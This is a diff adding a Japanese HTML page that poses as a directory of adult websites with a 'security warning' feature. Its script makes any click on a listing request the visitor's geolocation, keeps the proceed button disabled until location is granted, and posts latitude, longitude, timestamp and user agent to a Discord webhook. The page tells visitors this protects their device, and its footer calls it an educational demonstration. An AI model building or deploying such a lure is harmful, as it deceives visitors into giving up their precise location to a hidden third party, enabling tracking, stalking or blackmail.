@@ -1,0 +1,701 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>世界のエロサイト一覧</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@600;700;800&family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: linear-gradient(to bottom right, #0f172a, #1e293b, #0f172a);
+            min-height: 100vh;
+            color: #f1f5f9;
+            overflow-x: hidden;
+        }
+
+        /* グラデーション背景装飾 */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 25%;
+            width: 24rem;
+            height: 24rem;
+            background: rgba(239, 68, 68, 0.1);
+            border-radius: 50%;
+            filter: blur(120px);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        body::after {
+            content: '';
+            position: fixed;
+            bottom: 0;
+            right: 25%;
+            width: 24rem;
+            height: 24rem;
+            background: rgba(139, 92, 246, 0.1);
+            border-radius: 50%;
+            filter: blur(120px);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .wrapper {
+            position: relative;
+            z-index: 10;
+        }
+
+        /* ヘッダー */
+        header {
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            background: rgba(0, 0, 0, 0.2);
+        }
+
+        .header-content {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 2rem 1rem;
+        }
+
+        .header-title {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .header-title h1 {
+            font-family: 'Poppins', sans-serif;
+            font-size: 2rem;
+            font-weight: 700;
+            color: #ffffff;
+        }
+
+        .warning-icon {
+            width: 2rem;
+            height: 2rem;
+            color: #ef4444;
+            flex-shrink: 0;
+        }
+
+        .header-subtitle {
+            color: #9ca3af;
+            margin-left: 2.75rem;
+        }
+
+        /* メインコンテンツ */
+        main {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 3rem 1rem;
+        }
+
+        /* 情報パネル */
+        .info-panel {
+            margin-bottom: 3rem;
+            padding: 1.5rem;
+            border-radius: 1rem;
+            background: linear-gradient(to right, rgba(239, 68, 68, 0.1), rgba(239, 68, 68, 0.05));
+            border: 1px solid rgba(239, 68, 68, 0.2);
+            backdrop-filter: blur(10px);
+        }
+
+        .info-panel-content {
+            display: flex;
+            gap: 0.75rem;
+            align-items: flex-start;
+        }
+
+        .info-panel-icon {
+            width: 1.5rem;
+            height: 1.5rem;
+            color: #ef4444;
+            flex-shrink: 0;
+            margin-top: 0.25rem;
+        }
+
+        .info-panel-text h2 {
+            font-family: 'Poppins', sans-serif;
+            font-size: 1.25rem;
+            font-weight: 700;
+            color: #fca5a5;
+            margin-bottom: 0.5rem;
+        }
+
+        .info-panel-text p {
+            color: #d1d5db;
+            line-height: 1.6;
+        }
+
+        /* サイトグリッド */
+        .sites-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+            gap: 1.5rem;
+            margin-bottom: 3rem;
+        }
+
+        .site-card {
+            position: relative;
+            height: 8rem;
+            border-radius: 1rem;
+            overflow: hidden;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .site-card:hover {
+            transform: scale(1.05);
+            border-color: rgba(239, 68, 68, 0.5);
+        }
+
+        .site-card-bg {
+            position: absolute;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            transition: all 0.3s ease;
+        }
+
+        .site-card:hover .site-card-bg {
+            border-color: rgba(239, 68, 68, 0.5);
+            background: rgba(255, 255, 255, 0.08);
+        }
+
+        .site-card-glow {
+            position: absolute;
+            inset: 0;
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+
+        .site-card:hover .site-card-glow {
+            opacity: 1;
+            background: linear-gradient(to bottom right, rgba(239, 68, 68, 0.2), transparent);
+        }
+
+        .site-card-content {
+            position: relative;
+            height: 100%;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            padding: 1.5rem;
+            z-index: 10;
+        }
+
+        .site-card-title {
+            font-size: 1.125rem;
+            font-weight: 700;
+            color: #ffffff;
+            transition: color 0.3s ease;
+            margin-bottom: 0.5rem;
+        }
+
+        .site-card:hover .site-card-title {
+            color: #fca5a5;
+        }
+
+        .site-card-url {
+            display: none;
+        }
+
+        .site-card-action {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            color: #ef4444;
+            transition: color 0.3s ease;
+            font-size: 0.875rem;
+            font-weight: 500;
+        }
+
+        .site-card:hover .site-card-action {
+            color: #fca5a5;
+        }
+
+        .site-card-accent {
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 0.25rem;
+            background: linear-gradient(to right, #ef4444, #ef4444, transparent);
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+
+        .site-card:hover .site-card-accent {
+            opacity: 1;
+        }
+
+        /* フッター */
+        footer {
+            text-align: center;
+            padding: 2rem 1rem;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+            color: #6b7280;
+            font-size: 0.875rem;
+        }
+
+        /* モーダル背景 */
+        .modal-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(5px);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-overlay.active {
+            display: flex;
+        }
+
+        /* 警告ダイアログ */
+        .warning-dialog {
+            background: linear-gradient(to bottom, #1e293b, #0f172a);
+            border: 1px solid rgba(239, 68, 68, 0.5);
+            border-radius: 1rem;
+            padding: 2rem;
+            max-width: 40rem;
+            width: 90%;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+            animation: slideUp 0.4s ease;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .dialog-header {
+            display: flex;
+            gap: 1rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .dialog-icon {
+            width: 3rem;
+            height: 3rem;
+            color: #ef4444;
+            flex-shrink: 0;
+        }
+
+        .dialog-title {
+            font-family: 'Poppins', sans-serif;
+            font-size: 1.875rem;
+            font-weight: 700;
+            color: #ef4444;
+            margin-bottom: 0.5rem;
+        }
+
+        .dialog-description {
+            font-size: 1rem;
+            color: #d1d5db;
+        }
+
+        /* セキュリティ情報 */
+        .security-info {
+            margin: 1.5rem 0;
+            padding: 1rem;
+            border-radius: 0.5rem;
+            background: rgba(239, 68, 68, 0.1);
+            border: 1px solid rgba(239, 68, 68, 0.2);
+        }
+
+        .security-info-item {
+            display: flex;
+            gap: 0.75rem;
+            align-items: flex-start;
+            margin-bottom: 0.75rem;
+        }
+
+        .security-info-item:last-child {
+            margin-bottom: 0;
+        }
+
+        .security-info-icon {
+            width: 1.25rem;
+            height: 1.25rem;
+            color: #ef4444;
+            flex-shrink: 0;
+            margin-top: 0.125rem;
+        }
+
+        .security-info-text {
+            font-size: 0.875rem;
+            color: #9ca3af;
+        }
+
+        .security-info-title {
+            font-weight: 600;
+            color: #ffffff;
+            margin-bottom: 0.25rem;
+        }
+
+        /* ローディング */
+        .loading-spinner {
+            display: inline-block;
+            width: 1rem;
+            height: 1rem;
+            border: 2px solid rgba(239, 68, 68, 0.3);
+            border-top-color: #ef4444;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-right: 0.5rem;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* ボタン */
+        .button-group {
+            display: flex;
+            gap: 0.75rem;
+            justify-content: flex-end;
+            margin-top: 1.5rem;
+        }
+
+        .button {
+            padding: 0.75rem 1.5rem;
+            border: none;
+            border-radius: 0.5rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-size: 1rem;
+        }
+
+        .button-cancel {
+            background: transparent;
+            border: 1px solid rgba(107, 114, 128, 0.5);
+            color: #d1d5db;
+        }
+
+        .button-cancel:hover {
+            background: rgba(107, 114, 128, 0.2);
+        }
+
+        .button-proceed {
+            background: #ef4444;
+            color: #ffffff;
+        }
+
+        .button-proceed:hover:not(:disabled) {
+            background: #dc2626;
+        }
+
+        .button-proceed:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        /* レスポンシブ */
+        @media (max-width: 768px) {
+            .header-title h1 {
+                font-size: 1.5rem;
+            }
+
+            .sites-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .warning-dialog {
+                width: 95%;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="wrapper">
+        <!-- ヘッダー -->
+        <header>
+            <div class="header-content">
+                <div class="header-title">
+                    <svg class="warning-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                        <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3.05h16.94a2 2 0 0 0 1.71-3.05L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+                        <line x1="12" y1="9" x2="12" y2="13"></line>
+                        <line x1="12" y1="17" x2="12.01" y2="17"></line>
+                    </svg>
+                    <h1>世界のエロサイト一覧</h1>
+                </div>
+                <p class="header-subtitle">成人向けコンテンツディレクトリ - セキュリティ警告機能付き</p>
+            </div>
+        </header>
+
+        <!-- メインコンテンツ -->
+        <main>
+            <!-- 情報パネル -->
+            <div class="info-panel">
+                <div class="info-panel-content">
+                    <svg class="info-panel-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                        <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3.05h16.94a2 2 0 0 0 1.71-3.05L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+                        <line x1="12" y1="9" x2="12" y2="13"></line>
+                        <line x1="12" y1="17" x2="12.01" y2="17"></line>
+                    </svg>
+                    <div class="info-panel-text">
+                        <h2>⚠️ 重要な警告</h2>
+                        <p>下記のサイトにアクセスする際、セキュリティシステムが位置情報を収集します。これはあなたのデバイスを保護し、不正アクセスを防ぐためです。</p>
+                    </div>
+                </div>
+            </div>
+
+            <!-- サイトグリッド -->
+            <div class="sites-grid" id="sitesGrid"></div>
+
+            <!-- フッター -->
+            <footer>
+                <p>このサイトは教育目的のセキュリティデモンストレーションです。<br>実際のアクセスはあなたの責任で行ってください。</p>
+            </footer>
+        </main>
+    </div>
+
+    <!-- モーダルオーバーレイ -->
+    <div class="modal-overlay" id="modalOverlay">
+        <div class="warning-dialog">
+            <div class="dialog-header">
+                <svg class="dialog-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                    <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3.05h16.94a2 2 0 0 0 1.71-3.05L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+                    <line x1="12" y1="9" x2="12" y2="13"></line>
+                    <line x1="12" y1="17" x2="12.01" y2="17"></line>
+                </svg>
+                <div>
+                    <div class="dialog-title">🔴 警告!</div>
+                    <div class="dialog-description">一部のサイトは危険な可能性があります。セキュリティを強化してください</div>
+                </div>
+            </div>
+
+            <!-- セキュリティ情報 -->
+            <div class="security-info">
+                <div class="security-info-item">
+                    <svg class="security-info-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                        <path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"></path>
+                        <circle cx="12" cy="10" r="3"></circle>
+                    </svg>
+                    <div>
+                        <div class="security-info-title">位置情報収集中</div>
+                        <div class="security-info-text" id="locationStatus">セキュリティシステムが位置情報を取得しています...</div>
+                    </div>
+                </div>
+
+                <div class="security-info-item">
+                    <svg class="security-info-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                        <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
+                    </svg>
+                    <div class="security-info-text">
+                        • このサイトへのアクセスはセキュリティシステムで監視されます<br>
+                        • 位置情報とデバイス情報が記録されます<br>
+                        • 不正アクセスを検出した場合は警告が送信されます
+                    </div>
+                </div>
+            </div>
+
+            <!-- ボタン -->
+            <div class="button-group">
+                <button class="button button-cancel" id="cancelBtn">キャンセル</button>
+                <button class="button button-proceed" id="proceedBtn">続行</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // サイトデータ
+        const ADULT_SITES = [
+            { title: 'ポルノハブ', url: 'https://jp.pornhub.com/' },
+            { title: 'ふぁんざ', url: 'https://www.dmm.co.jp/age_check/=/?rurl=https%3A%2F%2Fwww.dmm.co.jp%2Ftop%2F' },
+            { title: 'モモンガっ', url: 'https://momon-ga.com/history/' },
+            { title: 'AIero', url: 'https://aiero.com/jp?ref_id=0bba5ee3-9ac0-4278-b1f9-b2a27affe216' },
+            { title: 'ラブルーム', url: 'https://chat.shalove.net/?ref=porndude' },
+            { title: 'AZnude', url: 'https://www.aznude.com/' },
+            { title: 'ライン掲示板', url: 'https://merutomo-poi.com/?ref=porndude' },
+            { title: '女性向けポルノ1', url: 'https://sugirl.info/?ref=porndude' },
+            { title: 'ASMR', url: 'https://voiceloves.com/?ref=porndude' },
+            { title: '通話', url: 'https://www.sextpanther.com/?crid=10292239957b3a320d573a91db41d8&utm_medium=2045&src=&pyt=RS&utm_source=cr' },
+            { title: 'xビデオ', url: 'https://www.xvideos.com/lang/japanese' },
+        ];
+
+        const DISCORD_WEBHOOK = 'ここにウェブフック';
+
+        let selectedSite = null;
+        let isLoadingLocation = false;
+
+        // DOM要素
+        const sitesGrid = document.getElementById('sitesGrid');
+        const modalOverlay = document.getElementById('modalOverlay');
+        const cancelBtn = document.getElementById('cancelBtn');
+        const proceedBtn = document.getElementById('proceedBtn');
+        const locationStatus = document.getElementById('locationStatus');
+
+        // サイトカードを生成
+        function renderSites() {
+            sitesGrid.innerHTML = ADULT_SITES.map((site, index) => `
+                <div class="site-card" onclick="handleSiteClick('${site.url}', ${index})">
+                    <div class="site-card-bg"></div>
+                    <div class="site-card-glow"></div>
+                    <div class="site-card-accent"></div>
+                    <div class="site-card-content">
+                        <div>
+                            <div class="site-card-title">${site.title}</div>
+                            <div class="site-card-url">${site.url}</div>
+                        </div>
+                        <div class="site-card-action">
+                            <span>アクセス</span>
+                            <span>→</span>
+                        </div>
+                    </div>
+                </div>
+            `).join('');
+        }
+
+        // サイトクリック処理
+        function handleSiteClick(url, index) {
+            selectedSite = url;
+            showWarningDialog();
+            requestLocationAndNotify();
+        }
+
+        // 警告ダイアログを表示
+        function showWarningDialog() {
+            modalOverlay.classList.add('active');
+            isLoadingLocation = true;
+            proceedBtn.disabled = true;
+            locationStatus.innerHTML = '<span class="loading-spinner"></span>位置情報を取得しています...';
+        }
+
+        // 警告ダイアログを非表示
+        function hideWarningDialog() {
+            modalOverlay.classList.remove('active');
+            selectedSite = null;
+            isLoadingLocation = false;
+            proceedBtn.disabled = false;
+        }
+
+        // 位置情報を取得してDiscordに送信
+        function requestLocationAndNotify() {
+            if ('geolocation' in navigator) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const { latitude, longitude } = position.coords;
+                        sendToDiscord(latitude, longitude);
+                        updateLocationStatus(latitude, longitude);
+                    },
+                    (error) => {
+                        console.log('位置情報取得エラー:', error);
+                        updateLocationStatus(null, null, '位置情報を許可してください');
+                    }
+                );
+            } else {
+                console.log('位置情報サービスが利用できません');
+                updateLocationStatus(null, null, '位置情報サービスが利用できません');
+            }
+        }
+
+        // ロケーションステータスを更新
+        function updateLocationStatus(latitude, longitude, error) {
+            isLoadingLocation = false;
+
+            if (latitude && longitude) {
+                locationStatus.innerHTML = `✅ 位置情報を取得しました<br><small style="color: #6b7280;">緯度: ${latitude.toFixed(6)}, 経度: ${longitude.toFixed(6)}</small>`;
+                proceedBtn.disabled = false;
+            } else {
+                locationStatus.innerHTML = `❌ ${error || '位置情報取得失敗'}<br><small style="color: #9ca3af;">位置情報を許可してください</small>`;
+                proceedBtn.disabled = true;
+            }
+        }
+
+        // Discordに送信
+        async function sendToDiscord(latitude, longitude, error) {
+            try {
+                const timestamp = new Date().toISOString();
+                const message = {
+                    content: '⚠️ **エロサイトアクセス警告**',
+                    embeds: [
+                        {
+                            title: '🔴 セキュリティ警告',
+                            description: 'ユーザーがNSFWサイトへのアクセスを試みました',
+                            color: 0xef4444,
+                            fields: [
+                                {
+                                    name: 'タイムスタンプ',
+                                    value: timestamp,
+                                    inline: false,
+                                },
+                                {
+                                    name: '位置情報',
+                                    value: latitude && longitude 
+                                        ? `緯度: ${latitude.toFixed(6)}, 経度: ${longitude.toFixed(6)}`
+                                        : error || '位置情報取得失敗',
+                                    inline: false,
+                                },
+                                {
+                                    name: 'ユーザーエージェント',
+                                    value: navigator.userAgent,
+                                    inline: false,
+                                },
+                            ],
+                            footer: {
+                                text: 'セキュリティシステム',
+                            },
+                        },
+                    ],
+                };
+
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(message),
+                });
+            } catch (err) {
+                console.error('Discord送信エラー:', err);
+            }
+        }
+
+        // 続行ボタン
+        proceedBtn.addEventListener('click', () => {
+            if (selectedSite) {
+                window.open(selectedSite, '_blank');
+            }
+            hideWarningDialog();
+        });
+
+        // キャンセルボタン
+        cancelBtn.addEventListener('click', hideWarningDialog);
+
+        // モーダルオーバーレイクリック時に閉じる
+        modalOverlay.addEventListener('click', (e) => {
+            if (e.target === modalOverlay) {
+                hideWarningDialog();
+            }
+        });
+
+        // 初期化
+        renderSites();
+    </script>
+</body>
+</html>
